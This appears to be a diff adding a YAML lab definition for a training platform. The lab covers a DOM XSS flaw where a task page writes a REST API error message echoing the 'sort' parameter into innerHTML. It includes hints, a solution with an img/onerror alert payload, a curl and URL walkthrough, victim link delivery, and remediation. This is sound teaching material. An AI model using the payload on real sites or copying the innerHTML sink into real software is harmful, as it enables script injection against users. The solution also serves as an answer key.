@@ -1,0 +1,88 @@
+id: rest-task-sort-error
+order: 37
+title: DOM XSS through the sort parameter's error message
+category: rest-api
+technique: dom
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: intermediate
+summary: My tasks passes its sort order to the REST API and shows the API's error message when the sort is refused.
+description: |
+  **My tasks** keeps its sort order in the address (`/tasks?sort=due`) and passes it on to
+  `GET /api/v2/tasks`. Learn the sort parameter's grammar from the API, then find out what the page does
+  with the API's answer when the sort is not one it knows.
+
+  Make script run in **Priya Shah**'s browser with a link to My tasks. Send it with *Deliver link to victim*.
+application:
+  feature: My tasks — sort order
+  route: /tasks?sort=
+  method: GET /tasks?sort= → GET /api/v2/tasks?sort= (400 error) → browser DOM
+vulnerable_input:
+  source: URL query parameter of the page, forwarded to the API
+  name: sort
+output_context: HTML element content written by the page script (innerHTML of the status line)
+sink: showProblem() in src/client/pages/tasks.js — status.innerHTML = `…${error.message}`
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-209
+      name: Generation of Error Message Containing Sensitive Information
+learning_objectives:
+  - Learn a parameter's grammar (comma-separated fields, "-" for descending) from the API's documentation and errors.
+  - See an API error that echoes the request become a DOM XSS source for the client that displays it.
+  - Treat JSON error messages as data, like any other API field.
+prerequisites:
+  - Completed "DOM XSS from task labels in the REST API's JSON".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya's browser shows /tasks from the link you sent her.
+  marker: dialog
+  delivery: url
+  victim: priya.shah
+  url_pattern: ^/tasks$
+  route_pattern: ^/tasks$
+  victim_steps:
+    - login: victim
+    - goto: '{{deliveredUrl}}'
+    - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-task-sort-error).
+  control_api: 'POST /control/activate {"labId": "rest-task-sort-error", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/client/pages/tasks.js
+  region: lab:rest-task-sort-error
+  vulnerable: showProblem() writes the API's error message into the status line with innerHTML.
+  secure: showProblem() writes the message as text.
+  secure_reference: services/app/src/client/pages/tasks.js (#region lab:rest-task-sort-error, secure branch)
+  data_flow:
+    - 'Source: /tasks?sort=… (a link)'
+    - 'Transfer: the page calls GET /api/v2/tasks?assignee=me&status=open&sort=…'
+    - 'API: 400 {"error": {"code": "invalid_sort", "message": "Cannot sort by ''<field>''. Sortable fields: …"}}'
+    - 'Sink: status.innerHTML = `<strong>Could not load your tasks.</strong> ${error.message}`'
+  root_cause: >-
+    The API's error message repeats the request, which is fine in JSON. The page then treats that message as
+    trusted markup, so the request parameter reaches an HTML sink through the API.
+  remediation: >-
+    Display API messages as text (textContent). Clients should show their own wording for known error codes
+    rather than the server's message.
+hints:
+  - Change the sort on My tasks and watch the address and the API request in the Network tab.
+  - Ask the API to sort by a field that does not exist. What does the error say, and where does the page show it?
+  - A sort is a comma-separated list of fields, so keep commas out of your field name.
+solution:
+  payload: '<img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. `curl -H "Authorization: Bearer $KEY" "http://localhost:8280/api/v2/tasks?sort=-due,title"` works;
+       `sort=colour` returns `400 {"error":{"code":"invalid_sort","message":"Cannot sort by 'colour'. Sortable fields: …"}}`.
+    2. Open `/tasks?sort=colour` in the app: the status line shows that message.
+    3. Put markup in the field name (no commas):
+       `http://localhost:8280/tasks?sort=%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E` — the alert fires.
+    4. Paste the URL into **Deliver link to victim**.
+regression:
+  deliver: /tasks?sort=%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E
